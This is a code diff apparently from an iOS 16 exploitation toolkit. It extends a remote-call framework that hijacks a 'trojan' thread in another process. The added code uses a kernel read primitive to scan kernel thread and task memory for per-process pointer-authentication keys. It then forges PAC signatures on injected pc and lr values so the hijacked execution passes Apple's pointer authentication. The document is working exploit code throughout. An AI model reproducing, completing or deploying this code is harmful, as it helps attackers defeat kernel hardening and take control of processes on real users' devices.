@@ -1082,6 +1082,9 @@ bool set_exception_port_on_thread(mach_port_t exceptionPort, uint64_t currThread
 
 int g_RC_inlineSign = 0;   // 1 = sign with the inline pacia (shared user IA key)
 int g_RC_plainDisc  = 0;   // 1 = plain "pc"/"lr" discriminator, 0 = blended
+// BUG-072: per-process PAC keys discovered by the runtime scan (thread or task).
+uint64_t g_RC_pacKeyA = 0, g_RC_pacKeyB = 0;
+int g_RC_pacKeyFound = 0;
 
 void sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint64_t pc, uint64_t lr)
 {
@@ -1102,7 +1105,8 @@ void sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint
             flags &= ~__DARWIN_ARM_THREAD_STATE64_FLAGS_KERNEL_SIGNED_PC;
             state->__flags = flags;
             state->__pc = g_RC_inlineSign ? pacia(pc, discPC)
-                                          : remote_pac(signingThread, pc, discPC);
+                          : (g_RC_pacKeyFound ? remote_pac_ex(pc, discPC, g_RC_pacKeyA, g_RC_pacKeyB)
+                                              : remote_pac(signingThread, pc, discPC));
         }
         if (lr) {
             uint32_t flags = state->__flags;
@@ -1110,7 +1114,8 @@ void sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint
                        __DARWIN_ARM_THREAD_STATE64_FLAGS_IB_SIGNED_LR);
             state->__flags = flags;
             state->__lr = g_RC_inlineSign ? pacia(lr, discLR)
-                                          : remote_pac(signingThread, lr, discLR);
+                          : (g_RC_pacKeyFound ? remote_pac_ex(lr, discLR, g_RC_pacKeyA, g_RC_pacKeyB)
+                                              : remote_pac(signingThread, lr, discLR));
         }
         return;
     }
@@ -2091,35 +2096,38 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                inlPlain, inlBlend, keyOk, exc.threadState.__flags);
         if (!keyOk) {
             // BUG-072 universal fallback: on 16.x the kernel signs with the
-            // per-process jop_pid key (ml_enable_user_jop_key is honored), but
-            // the hardcoded jop_pid offset reads a poison (0xfeedface...). Scan
-            // the thread struct for the offset whose key reproduces the
-            // kernel's own signature — device-independent, no per-device table.
-            uint64_t foundOff = 0, fA = 0, fB = 0;
+            // per-process jop_pid key (ml_enable_user_jop_key honored), but the
+            // hardcoded offset reads a poison. Scan thread AND task for the key
+            // VALUE that reproduces the kernel's own signature, then store it and
+            // sign every later call with it — device-independent, no offset table.
+            uint64_t fA = 0, fB = 0;
             int fPlain = 0, attempts = 0;
-            for (uint32_t o = 0x80; o <= 0x380 && !foundOff && attempts < 110; o += 8) {
-                uint64_t v = kread64(g_RC_trojanThreadAddr + o);
-                // plausible per-process key: nonzero, not the poison marker, not a kernel VA
-                if (v == 0 || v == 0xfeedfacefeedfad5ULL || (v >> 40) == 0xffffffULL) continue;
-                uint64_t p = kread64(g_RC_trojanThreadAddr + o - 8);
-                uint64_t s;
-                attempts++; s = remote_pac_ex(realPc, discB, p, v);
-                if (s == kern) { foundOff = o; fA = p; fB = v; fPlain = 0; break; }
-                attempts++; s = remote_pac_ex(realPc, discB, v, p);
-                if (s == kern) { foundOff = o; fA = v; fB = p; fPlain = 0; break; }
-                attempts++; s = remote_pac_ex(realPc, discP, p, v);
-                if (s == kern) { foundOff = o; fA = p; fB = v; fPlain = 1; break; }
-                attempts++; s = remote_pac_ex(realPc, discP, v, p);
-                if (s == kern) { foundOff = o; fA = v; fB = p; fPlain = 1; break; }
-            }
-            if (foundOff) {
-                off_thread_machine_jop_pid = foundOff;
-                off_thread_machine_rop_pid = foundOff - 8;
-                g_RC_inlineSign = 0;
-                g_RC_plainDisc = fPlain;
-                keyOk = true;
-                printf("[rc16] PAC key scan: jop_pid offset=0x%x plain=%d keyA=0x%llx keyB=0x%llx — proceeding (universal)\n",
-                       foundOff, fPlain, fA, fB);
+            uint64_t bases[2] = { g_RC_trojanThreadAddr, g_RC_taskAddr };
+            uint32_t lo[2] = { 0x100, 0x8 }, hi[2] = { 0x280, 0x200 };
+            for (int bi = 0; bi < 2 && !g_RC_pacKeyFound; bi++) {
+                uint64_t base = bases[bi];
+                if (!base) continue;
+                for (uint32_t o = lo[bi]; o <= hi[bi] && !g_RC_pacKeyFound && attempts < 120; o += 8) {
+                    uint64_t v = kread64(base + o);
+                    if (v == 0 || v == 0xfeedfacefeedfad5ULL || (v >> 40) == 0xffffffULL) continue;
+                    uint64_t p = kread64(base + o - 8);
+                    uint64_t s;
+                    attempts++; s = remote_pac_ex(realPc, discP, p, v);
+                    if (s == kern) { fA = p; fB = v; fPlain = 1; g_RC_pacKeyFound = 1; break; }
+                    attempts++; s = remote_pac_ex(realPc, discP, v, p);
+                    if (s == kern) { fA = v; fB = p; fPlain = 1; g_RC_pacKeyFound = 1; break; }
+                    attempts++; s = remote_pac_ex(realPc, discB, p, v);
+                    if (s == kern) { fA = p; fB = v; fPlain = 0; g_RC_pacKeyFound = 1; break; }
+                    attempts++; s = remote_pac_ex(realPc, discB, v, p);
+                    if (s == kern) { fA = v; fB = p; fPlain = 0; g_RC_pacKeyFound = 1; break; }
+                }
+                if (g_RC_pacKeyFound) {
+                    g_RC_pacKeyA = fA; g_RC_pacKeyB = fB;
+                    g_RC_plainDisc = fPlain; g_RC_inlineSign = 0;
+                    keyOk = true;
+                    printf("[rc16] PAC key scan: %s+0x%x plain=%d keyA=0x%llx keyB=0x%llx — proceeding (universal)\n",
+                           bi == 0 ? "thread" : "task", 0, fPlain, fA, fB);
+                }
             }
         }
         if (!keyOk) {
@@ -2133,18 +2141,17 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             g_RC_success = false;
             return -1;
         }
-        // Key matches the kernel. If the inline pacia reproduces it, the user IA
-        // key is shared and we can sign directly (no local-thread key copy).
-        // The exception-reply set_state path blends the diversifier, so keep the
-        // blended discriminator for the actual signing.
-        if (inlPlain == kern || inlBlend == kern) {
-            g_RC_inlineSign = 1;
-            g_RC_plainDisc = 0;
-            printf("[rc16] PAC signer=inline — proceeding\n");
-        } else {
-            g_RC_inlineSign = 0;
-            g_RC_plainDisc = 0;
-            printf("[rc16] PAC signer=remote_pac — proceeding\n");
+        // Key matches the kernel. Pick the signer (inline pacia vs remote key
+        // copy) AND the discriminator form (plain vs blended) that actually
+        // reproduced the kernel's signature — the set_state reply uses the same
+        // flags, so the same form applies when signing.
+        if (!g_RC_pacKeyFound) {
+            bool plainMatched = (inlPlain == kern) || (sigPlain == kern);
+            bool inlineMatched = (inlPlain == kern) || (inlBlend == kern);
+            g_RC_inlineSign = inlineMatched ? 1 : 0;
+            g_RC_plainDisc = plainMatched ? 1 : 0;
+            printf("[rc16] PAC signer=%s disc=%s — proceeding\n",
+                   inlineMatched ? "inline" : "remote_pac", plainMatched ? "plain" : "blend");
         }
     }
 
